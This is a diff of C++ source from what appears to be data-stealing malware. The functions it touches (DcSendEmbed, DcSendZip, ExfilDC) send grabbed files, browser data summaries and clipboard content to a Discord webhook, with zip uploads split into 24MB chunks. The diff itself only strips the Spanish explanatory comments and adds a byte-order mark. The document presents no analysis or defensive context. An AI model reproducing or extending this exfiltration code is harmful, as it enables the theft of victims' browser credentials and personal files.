@@ -1,4 +1,4 @@
-#include "discord.h"
+﻿#include "discord.h"
 #include "report.h"
 #include "../net/http.h"
 #include "../net/multipart.h"
@@ -19,7 +19,7 @@ bool DcSendEmbed(const std::string& title, const std::string& desc) {
                      + std::to_string(kColor) + "}]}";
     std::string resp;
     bool ok = HttpPostJson(url, body, resp);
-    Sleep(700);  // pacing anti-flood del webhook
+    Sleep(700);
     return ok;
 }
 
@@ -28,7 +28,7 @@ bool DcSendClipEmbed(const std::string& caption) {
 }
 
 static bool DcSendZip(const Package& pkg, const std::string& embedJson) {
-    // ZIP en partes de 24MB (limite de adjunto), con reintento y diagnostico
+
     std::cout << "[dc] zip " << pkg.zipName << " " << (pkg.data.size() / 1024) << " KB\n";
     std::wstring url = Utf8ToWide(DC_WEBHOOK);
     const size_t kChunk = 24 * 1024 * 1024;
@@ -178,7 +178,7 @@ void ExfilDC(const std::string& spark, const std::string& clip,
     if (DcSendEmbed("Files", BuildFileGrabMsg(fg))) std::cout << "[dc] files sent\n";
     else std::cout << "[dc] files error\n";
 
-    // Un solo zip final con todo (embed de resumen + adjunto)
+
     std::string emb = "{\"title\":\"Browsers\",\"description\":\""
                     + JsonEscape(TruncUtf8(brow.summary, 4000)) + "\",\"color\":"
                     + std::to_string(kColor) + "}";
